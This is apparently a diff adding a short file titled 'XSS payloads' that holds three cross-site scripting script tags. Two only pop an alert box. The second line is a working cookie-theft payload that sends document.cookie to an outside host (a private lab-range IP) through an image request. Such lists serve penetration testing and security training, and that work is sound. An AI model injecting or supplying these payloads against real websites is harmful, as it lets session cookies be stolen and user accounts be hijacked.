@@ -1,0 +1,4 @@
+﻿# XSS payloads
+<script>alert(1)</script>
+<script>new Image().src='http://192.168.56.101/log?c='+document.cookie</script>
+<script>alert('reflected')</script>
